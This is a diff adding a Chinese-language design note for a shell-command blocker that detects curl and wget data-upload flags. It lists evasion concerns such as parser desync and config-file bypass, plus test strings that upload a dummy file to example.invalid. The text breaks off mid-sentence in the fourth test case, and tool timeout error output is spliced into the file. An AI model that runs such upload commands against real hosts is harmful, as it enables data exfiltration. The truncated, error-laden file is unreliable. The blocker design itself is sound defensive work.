@@ -1,0 +1,16 @@
+### 紅隊設計意見
+1. **改採區分大小寫狀態機**：以 `shlex.split` 切詞（引號不完整或切詞失敗採 Fail-Closed 硬封鎖），依 GNU getopt 語意逐 token 解析，保留硬封鎖、不白名單 shell，亦不提高觸發門檻。
+2. **防解析漂移（Desync）**：短選項群組逐字元掃描；僅對明確登錄為「必帶值且安全」的旗標（如 `-H`、`-o`）才消費同 token 剩餘字串或下一個 token。未知旗標絕不跳過下個 token（或直接阻斷），避免攻擊者藉解析差異藏匿 `-T`/`-d`。
+3. **補齊變體與間接上傳**：除 `-d/-F/-T` 外，涵蓋 `--data*`、`--form*`、`--upload-file`、`--json` 及 `wget` 的 `--post-*/--body-*`，並封鎖 `-K`/`--config` 防止設定檔繞過。
+
+### 假資料語法測試字串（不執行）
+1. **旗標大小寫**：`curl -fsSL https://example.invalid/`
+   - **不命中**。大小寫敏感解析下，`-f` 為 `--fail` 而非 `-F`（表單上傳），解決原誤殺。
+2. **短選項混合緊貼值**：`curl -sSTdummy.txt https://example.invalid/`
+   - **命中**。逐字元拆解 `-s`、`-S`（無值）後觸及 `-T`，其後緊貼的 `dummy.txt` 為上傳檔參數。
+3. **長短選項混用**：`wget -q --post-file=dummy.txt https://example.invalid/`
+   - **命中**。短選項 `-q` 後接長選項 `=` 賦值，切分鍵名識別 `--post-file` 觸發封鎖。
+4. **旗標作為 Header／URL 值**：`curl -H "X-K: -d 1" "https://example.invalid/?q=-F"`
+   - **不命中**。`-d 1` 已被 `-H[agy] print timeout after 1m0s with turn in progress; returning partial output
+error: print timeout after 1m0s with the turn still in progress; the response is partial
+AGY_ERROR: {"short_error":"print timeout after 1m0s with the turn still in progress; the response is partial","status":"DEADLINE_EXCEEDED","retryable":false,"reason":"print_timeout"}
